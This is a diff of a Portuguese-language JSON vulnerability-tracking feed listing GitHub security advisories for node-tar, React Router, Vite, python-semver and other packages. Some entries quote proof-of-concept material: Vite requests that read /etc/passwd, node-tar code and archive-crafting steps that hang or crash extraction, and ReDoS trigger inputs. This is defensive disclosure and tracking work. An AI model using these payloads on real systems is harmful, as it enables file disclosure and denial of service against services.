         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1335,7 +822,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1362,7 +849,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1389,7 +876,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1416,7 +903,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1443,7 +930,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1470,7 +957,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1497,7 +984,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1524,44 +1011,17 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
-      "id": "CVE-2026-139997",
-      "cve": "CVE-2026-139997",
-      "title": "React Router: Open redirect via tab character in redirect() paths — bypass of the CVE-2026-53669 / CVE-2026-40181 normalization",
-      "description": "Improper redirect URL handling in React Router may allow applications using untrusted redirect destinations to send users to attacker-controlled websites, potentially facilitating phishing attacks.\n\n**Affected Modes:** Data, Framework, RSC Data (unstable), and RSC Framework (unstable).\n\nExploitation requires an application to use attacker-controlled input as a redirect destination.",
+      "id": "CVE-2026-140230",
+      "cve": "CVE-2026-140230",
+      "title": "node-tar PathReservations.getDirs() quadratic memory amplification via unbounded symlink linkpath depth — uncatchable OOM process kill",
+      "description": "### Summary\n\nnode-tar's PathReservations.getDirs() materializes every parent-directory prefix of a given path as individual strings — an O(N²) operation. The existing maxDepth guard applies only to entry.path, not to entry.linkpath. A crafted archive with a shallow entry.path and a deeply-nested linkpath bypasses the guard entirely, forcing a catastrophic heap allocation. The resulting V8 OOM is uncatchable — try/catch, Promise .catch(), and process.on('uncaughtException') all fail to intercept it. A 181-byte gzip archive is sufficient to instantly kill any Node.js process attempting extraction.\n\n### Details\n\nROOT CAUSE\n\nnode-tar enforces a maxDepth=1024 segment cap on entry.path via its CHECKPATH routine. This guard is entirely absent for entry.linkpath — the target path of a symlink entry. PathReservations.reserve() unconditionally pushes entry.linkpath into its path list without any depth validation.\n\ngetDirs() then materializes every parent-directory prefix of that path as individual JavaScript strings. For a linkpath with N segments this produces N strings of average length N/2, totaling O(N²) memory. A linkpath with 10000 segments causes instant catastrophic heap exhaustion.\n\nThe GNU K (LongLink) extended-header mechanism allows a linkpath up to 1 MiB, roughly 524000 segments, which theoretically yields a ~275 GB memory allocation target.\n\nAFFECTED CODE\n\nsrc/path-reservations.ts — getDirs() function\nsrc/path-reservations.ts — reserve() function (no depth check before pushing linkpath)\nThe CHECKPATH routine in extract handling — only validates entry.path, not entry.linkpath\n\nATTACK VECTOR\n\n1. Craft a tar archive with a GNU K LongLink record that sets linkpath to N segments deep (a/a/a/.../x)\n2. Keep entry.path shallow (e.g. \"ln\") so the maxDepth guard passes\n3. Compress with gzip — 10000-segment archive compresses to 181 bytes\n4. Send to any service accepting .tar or .tar.gz uploads\n\nTHE UNCATCHABLE FAILURE MODE\n\nThe OOM occurs during PathReservations processing, before any filesystem syscall. V8 heap exhaustion at this stage cannot be intercepted by any JavaScript error handler. The process aborts with FATAL ERROR: Reached heap limit Allocation failed — JavaScript heap out of memory. No graceful recovery is possible.\n\nVERIFIED RESULTS (Termux, Node.js v24.18.0, tar 7.5.22)\n\nN=2000: 114MB heap, extracts normally\nN=5000 (12KB archive): 673MB heap, 3.9 seconds, ~55000x memory amplification\nN=10000 (22KB archive): instant fatal OOM, process aborted\n181-b",
       "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-7m2v-44vx-v55w",
-      "published": "2026-12-01T18:25:22+00:00",
-      "cvss": null,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-139997 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-7m2v-44vx-v55w",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-139998",
-      "cve": "CVE-2026-139998",
-      "title": "React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling",
-      "description": "A vulnerability in React Router’s route matching may cause excessive CPU consumption when processing specially crafted paths, potentially resulting in denial of service.\n\n**Affected Modes:** Declarative, Data, Framework, RSC Data (unstable), and RSC Framework (unstable).\n\nImpact may occur in the browser or on the server, depending on where route matching runs.",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-x8j4-g9rr-8j87",
-      "published": "2026-12-01T18:28:24+00:00",
+      "source_url": "https://github.com/advisories/GHSA-xm6h-2993-3ch9",
+      "published": "2026-12-02T18:33:13+00:00",
       "cvss": null,
       "severity": "high",
       "products": "Não informado na fonte",
@@ -1572,50 +1032,23 @@
       "stack_match": [],
       "priority": "P4",
       "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-139998 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-x8j4-g9rr-8j87",
+      "hunting": "Pesquisar CVE-2026-140230 nos logs de firewall, EDR, servidores e telemetria disponível.",
+      "ghsa": "GHSA-xm6h-2993-3ch9",
       "sources": [
         "GitHub Security Advisories"
       ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "first_seen": "2026-12-02T19:33:41.206599+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
-      "id": "CVE-2026-139999",
-      "cve": "CVE-2026-139999",
-      "title": "React Router: Cross-scheme CSRF bypass in Origin validation",
-      "description": "A flaw in React Router’s server-side origin validation may allow cross-site request forgery under certain deployment and session configurations, potentially enabling unauthorized actions on behalf of authenticated users.\n\n**Affected Modes:** Framework, RSC Data (unstable), and RSC Framework (unstable).\n\nExploitation depends on the application’s deployment, authentication cookie configuration, and use of server-side actions.",
+      "id": "CVE-2026-140231",
+      "cve": "CVE-2026-140231",
+      "title": "node-tar: Decompression within the ratio limit is buffered in memory without backpressure, and zero-size entries queue without bound",
+      "description": "### Summary\n\nThe GHSA-23hp-3jrh-7fp fix (7.5.19, commit 2812e93) aborts when the total decompressed size exceeds `maxDecompressionRatio` times the compressed size. That limits total work, not how much is held in memory at once. When reading from a file, each read chunk is inflated synchronously and its output is buffered in a paused `ReadEntry`, so memory use isn't bounded while staying under the ratio. In the same write, zero-size entries are queued without any limit.\n\n### Details\n\n| # | Location | Default options |\n|---|---|---|\n| VULN-008 | `src/parse.ts:576-577, 551-555, 343` → `src/read-entry.ts:131` | Yes (`x({file})`, `t({file})`) |\n| VULN-011 | `src/parse.ts:268-273` (same root cause) | Yes |\n\n### Proof of concept\n\n`exploit_tests/test_vuln_008_*` and `_011_` measure memory for a control archive and an attack archive against the unmodified 7.5.22 build. Output is in `exploit_tests/evidence/`. The tests were run on macOS.\n\n### Impact\n\nA service that extracts or lists untrusted compressed archives can be made to use much more memory than the archive size suggests, without hitting the ratio limit.\n\n### Suggested fix\n\nQueue compressed input and inflate in small slices only while consumers aren't paused, and stop accepting zero-size entries while the queue is non-empty. One patch covering both was validated on a copy of the source (`fixes/VULN-008.diff`).\n\n**Versions:** tested on 7.5.22 (main @ 2a22bfc). 7.5.23 changes only the publishing workflow (no `src/` changes), so it is affected too.\n\n### Reproduction bundle\n\nA bundle with the tests, recorded evidence and proposed fix diffs for this report is ready. This form takes no attachments, so I'll add it to the temporary private fork, or send it however you prefer.",
       "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-8wpx-2pj4-ggvx",
-      "published": "2026-12-01T18:27:30+00:00",
-      "cvss": null,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-139999 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-8wpx-2pj4-ggvx",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140008",
-      "cve": "CVE-2026-140008",
-      "title": "minimatch: Quadratic compile time for long wildcard patterns (regression in 11.0.0 `mergeRows`)",
-      "description": "**Summary.** `mergeRows()` (`src/index.ts` ~813-852, introduced in 2e1d896) iterates every part position and, for each row with a wildcard there, copies and joins the whole row to build a Map key. For a pattern made of many wildcard-only path parts this is quadratic in the number of parts, even with a single row. It runs in `new Minimatch`, so any uncached pattern pays it.\n\n**Measured** on 11.0.6 with a pattern of `*` parts joined by `/`: 1000 parts 22 ms, 2000 parts 72 ms, 4000 parts 190 ms, 8000 parts 805 ms (about 4× per doubling). Extrapolated to the 64 KB pattern limit (~32,000 parts), one compile blocks for roughly 13 s. A leading brace group of distinct words multiplies the rows and the cost.\n\n**Suggested fix.** Build merge keys incrementally (or hash per position) instead of joining the full row at each position, or skip merging when there is only one row; and count the work against `braceExpandMax` or a new limit.",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-cf2h-pxjq-68xw",
-      "published": "2026-12-01T18:00:15+00:00",
+      "source_url": "https://github.com/advisories/GHSA-9hmx-4f52-v64x",
+      "published": "2026-12-02T18:28:28+00:00",
       "cvss": null,
       "severity": "high",
       "products": "Não informado na fonte",
@@ -1626,94 +1059,13 @@
       "stack_match": [],
       "priority": "P4",
       "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140008 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-cf2h-pxjq-68xw",
+      "hunting": "Pesquisar CVE-2026-140231 nos logs de firewall, EDR, servidores e telemetria disponível.",
+      "ghsa": "GHSA-9hmx-4f52-v64x",
       "sources": [
         "GitHub Security Advisories"
       ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140010",
-      "cve": "CVE-2026-140010",
-      "title": "HTML Minifier Next: Regular expressions in `minify()` cause O(n²) backtracking on ignored and custom-fragment content",
-      "description": "## Summary\n\nhtml-minifier-next finds the last HTML tag inside htmlmin:ignore blocks with the expression /[\\s\\S]*<(\\/?[a-zA-Z][\\w:-]*)/. A large ignore block without a matching tag makes the greedy prefix rescan the content, so the public minify() API takes about 89 seconds for 256 KB.\n\nA second expression with the same flaw, `/^(\\s*)[\\s\\S]?(\\s)$/`, splits whitespace off matches of `ignoreCustomFragments`. A long whitespace run inside such a fragment triggers it with default options, since the default fragments cover `<? … ?>` and `<% … %>` (64 KB: about 3.3 s).\n\n## Affected component and version\n\n- Repository: `j9t/html-minifier-next`\n- Affected version(s): Affected version(s): all releases up to and including 9.1.1\n- Component: src/htmlminifier.js:691 (`RE_LAST_HTML_TAG`), :1795 (exec on `htmlmin:ignore` content, requires `collapseWhitespace`); src/htmlminifier.js:1279 (whitespace split of `ignoreCustomFragments` matches, default options)\n- Status: the vulnerable expression is present at the referenced revision; no fix was identified at the time of reporting.\n\nhtml-minifier is affected as well: The custom-fragment issue dates back to html-minifier 3.1.1, and 5.0.0, rebuilt on HTML Minifier Next 9.1.1, carries both.\n\n## Reproduction input\n\nminify() on a document containing a large htmlmin:ignore block whose content is plain text with no '<tag' terminator (N=256000 characters).\n\n## Measured timings\n\nThe following values were measured against the real code path described above. Times are wall-clock milliseconds.\n\n```\nnode e2e_htmlmin2.mjs → \"n=4000 len=4021 ms=5.8 / n=8000 len=8021 ms=20.8 / n=16000 len=16021 ms=92.7 / n=32000 len=32021 ms=333.0\"；node -e（64000/128000/256000）→ 1461 / 16511 / 89226 ms。源码 src/htmlminifier.js:691 `const RE_LAST_HTML_TAG = /[\\s\\S]*<(\\/?[a-zA-Z][\\w:-]*)/;`，使用点 :1795 `RE_LAST_HTML_TAG.exec(content)`；公开入口 :2997 `export const minify = async function (value, options)`。control（短 ignore 块）ms<1。\n```\n\nAdditional finding (maintainer)\n\nInput: `<p><?php a' + ' '.repeat(n) + 'a ?></p>`, minify() with default options.\n\nn=8000: 67 ms · n=16000: 206 ms · n=32000: 840 ms · n=64000: 3332 ms\n\nThe lazy `[\\s\\S]?` retries `(\\s)$` across the whole whitespace run at each step.\n\n## Impact\n\nA modest attacker-controlled input drives superlinear or unbounded regular-expression backtracking (or recursive stack exhaustion), occupying a CPU core for seconds to minutes and enabling denial of service against the affected service or library consumer.\n\n## Suggeste",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-9wmg-23wv-h297",
-      "published": "2026-12-01T17:56:57+00:00",
-      "cvss": null,
-      "severity": "high",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140010 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-9wmg-23wv-h297",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140095",
-      "cve": "CVE-2026-140095",
-      "title": "python-semver: Super-quadratic ReDoS in _LAST_NUMBER via attacker-controlled version strings",
-      "description": "## Summary\n`python-semver/python-semver` is the Python Semantic Versioning library published on PyPI as `semver`. At `src/semver/version.py:95` it defines:\n\n```python\n_LAST_NUMBER = re.compile(r\"(?:[^\\d]*(\\d+)[^\\d]*)+\")\n```\n\nThe pattern is used by `bump_build()` to find and increment the last numeric component of a version string's build metadata. Its outer repeated group `(?:[^\\d]*(\\d+)[^\\d]*)+` contains two unbounded `[^\\d]*` quantifiers plus `\\d+`, and adjacent repetitions can consume the same run of non-digit characters. When the build metadata is a long alphabetic string with no digits, the engine must try an enormous number of ways to divide that run among the quantifiers before the overall match fails, producing super-quadratic catastrophic backtracking, a CWE-1333 (Inefficient Regular Expression Complexity / ReDoS) condition.\n\nThe vulnerability is reachable end to end through the public API `semver.Version.parse(\"1.0.0+\" + \"a\" * N).bump_build()`: the library's `BUILD_IDENTIFIER` rule is `[0-9a-zA-Z-]+`, so an arbitrarily long all-letter build identifier parses successfully and is then passed to the vulnerable search. The untrusted input surface is any version string supplied by an external party: package manifests and dependency constraints, version validation in CI and release pipelines, registry metadata, SBOM imports, update-check services, and multi-tenant version-policy validation. A roughly 32 KB build identifier blocks the parsing process for about 15 seconds, and longer values reach minute scale. Python's regular-expression engine cannot be interrupted by a timeout during that work.\n\nThe ambiguity inside `_LAST_NUMBER` is structural: the trailing `[^\\d]*` of one iteration and the leading `[^\\d]*` of the next iteration can consume the same characters, and there is no separator that forces a unique division. With no digit anywhere in the input, the engine keeps generating new candidate partitions for the outer `+`, each of which must then fail at the mandatory digits, until the search has explored a combinatorial number of possibilities. The control run with interleaved digits confirms that the presence of a matchable `\\d` collapses the search to linear time.\n\n## Affected version\n- Repository: `python-semver/python-semver`; package: `semver`.\n- Affected release: latest release tag `3.1.0`, with master HEAD `f3c7138120d7f49e190bd7c555c6e7eb155b482d`; the pattern is present in both and unfixed.\n- Regex definition: `src/semver/version.py:95`.\n- ",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-3qgw-g8j9-rcg4",
-      "published": "2026-12-01T19:08:01+00:00",
-      "cvss": null,
-      "severity": "high",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140095 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-3qgw-g8j9-rcg4",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140098",
-      "cve": "CVE-2026-140098",
-      "title": "Vite [beta only]: files otuside `server.fs.allow` and not included in `server.fs.deny` can be served by two requests using `?worker`",
-      "description": "> [!IMPORTANT]\n> **This advisory only affects beta versions.**\n\n### Summary\n\nWith 8.4.0-beta.1, the contents of files that are outside [`server.fs.allow`](https://vite.dev/config/server-options#server-fs-allow) and not included in [`server.fs.deny`](https://vite.dev/config/server-options#server-fs-deny) can be returned to the browser.\n\n### Impact\n\nOnly apps that match the following conditions are affected:\n\n- explicitly exposes the Vite dev server to the network (using `--host` or [`server.host` config option](https://vitejs.dev/config/server-options.html#server-host))\n- the sensitive file exists is not specified by [server.fs.deny](https://vite.dev/config/server-options#server-fs-deny)\n- Uses v8.4.0-beta.1\n\n### Details\n\nIn 8.4.0-beta.1, a dev server can be made to serve any file outside `server.fs.allow` that is not matched by `server.fs.deny`, with two unauthenticated GET requests and no preconditions:\n\n1. `GET /@fs/<absolute-path>?worker&import`. The worker plugin generates a `WorkerWrapper` module whose body embeds the request-chosen path, and in doing so registers the absolute path in `config.environments.client.safeModulePaths`.\n2. `GET /@fs/<absolute-path>` 200 with the file content. The safeModulePaths check short-circuits before the `fs.allow` check.\n\nOnly `server.fs.deny` matches keep working after registration. `?sharedworker&import` triggers the same flow, and `?wasm` / `?init&import` / `?source&import` queries register `.wasm` files the same way.\n\nThis is new in 8.4. The poisoning write (`fileToDevUrl` → `safeModulePaths.addId`) was introduced by commit https://github.com/vitejs/vite/commit/e258ce140eef64cf89ff38c410125abd8726f274 (https://github.com/vitejs/vite/pull/23168).\n\n### PoC\n\nMinimal reproduction (two requests):\n\n```\n# 1) Before registration — correctly denied\nGET /@fs/etc/passwd\n-> 403 Restricted (\"The request id /etc/passwd is outside...\")\n\n# 2) Register the path via the worker query\nGET /@fs/etc/passwd?worker&import\n-> 200\n-> body: export default function WorkerWrapper(options) {\n     return new Worker(\"/@fs/etc/passwd?worker_file&type=module\", ...)\n   }\n\n# 3) Read — now allowed\nGET /@fs/etc/passwd\n-> 200 (text/javascript)\n-> body: root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:...\n```",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-qppr-rxr4-jjq2",
-      "published": "2026-12-01T19:02:48+00:00",
-      "cvss": null,
-      "severity": "medium",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140098 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-qppr-rxr4-jjq2",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "first_seen": "2026-12-02T19:33:41.206599+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1740,7 +1092,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1767,7 +1119,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1794,7 +1146,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1821,7 +1173,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1848,7 +1200,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1875,7 +1227,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1902,7 +1254,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1929,7 +1281,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1956,7 +1308,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -1983,7 +1335,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -2010,7 +1362,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -2037,7 +1389,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -2064,7 +1416,7 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     },
     {
@@ -2091,67 +1443,13 @@
         "GitHub Security Advisories"
       ],
       "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-140252",
-      "cve": "CVE-2026-140252",
-      "title": "node-tar UnpackSync never completes sync-stream extraction after any failing entry (PEND/UNPEND imbalance)",
-      "description": "### Summary\nWhen node-tar's synchronous stream extraction (`tar.x({ sync: true })` without the `file` option, or a directly-constructed `UnpackSync` stream) processes any archive entry that fails, the stream never emits `end`, `finish`, or `close`. A single failing entry, for example a hardlink whose target does not exist (one 512-byte entry), emits a `TAR_ENTRY_ERROR` warning and then hangs the stream. Consumers that await stream completion hang indefinitely on hostile or merely damaged input, with no error to catch because the warning is non-fatal by design.\n\n### Details\n`Unpack` (async) brackets each entry's filesystem work with `[PEND]()` / `[UNPEND]()` to hold the stream open until every entry settles; `[MAYBECLOSE]` emits completion only when `PENDING === 0`:\n\n```ts\n// src/unpack.ts:244-246\n[MAYBECLOSE]() { if (this[ENDED] && this[PENDING] === 0) { /* emit prefinish/finish/end */ } }\n// src/unpack.ts:436-447  (inherited by UnpackSync)\n[ONERROR](er, entry) {\n  if (er.name === 'CwdError') this.emit('error', er)\n  else { this.warn('TAR_ENTRY_ERROR', er, { entry }); this[UNPEND](); entry.resume() }   // PENDING--\n}\n// src/unpack.ts:728-729  async CHECKFS pends...\n[CHECKFS](entry) { this[PEND](); ... }\n```\n\n`UnpackSync[CHECKFS]` (src/unpack.ts:901) performs the same work but never calls `[PEND]()`, yet `UnpackSync` does not override `[ONERROR]`, so it inherits the async handler that unconditionally calls `[UNPEND]()` on any non-`CwdError` entry failure. A single failing entry therefore drives `PENDING` to `-1`. Because `[MAYBECLOSE]` requires exactly `0`, the negative counter permanently suppresses `end` / `finish` / `close`. (A separate fall-through in the same method, a missing `return` after the `rmdir` branch at src/unpack.ts:953-954, double-invokes `MAKEFS` on a directory-replacement entry, producing two warnings and `PENDING = -2`.)\n\n### PoC\nValidated on source main @ 2a22bfc and against the published npm package `tar@7.5.22`, Node v24.19.0.\n\n```js\n// npm i tar@7.5.22 ; node poc.cjs\nconst { Header, x } = require('tar'); const fs = require('fs')\nconst dir = '/tmp/sync-hang'; fs.rmSync(dir,{recursive:true,force:true}); fs.mkdirSync(dir,{recursive:true})\nconst b = Buffer.alloc(512)\nnew Header({ path:'ln', type:'Link', linkpath:'nonexistent', size:0, mode:0o644 }).encode(b,0)\nconst u = x({ sync: true, cwd: dir })          // the UnpackSync stream\nlet ended = false; const warns = []\nu.on('end', ()=>ended=true); u.on('finish', ()=>ended=true); u.on('warn'",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-25mm-r35j-6hgm",
-      "published": "2026-12-01T19:27:34+00:00",
-      "cvss": null,
-      "severity": "high",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-140252 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-25mm-r35j-6hgm",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
-      "status": "Novo"
-    },
-    {
-      "id": "CVE-2026-63194",
-      "cve": "CVE-2026-63194",
-      "title": "Bahmni-Core: Path traversal enables arbitrary file write via admin CSV import",
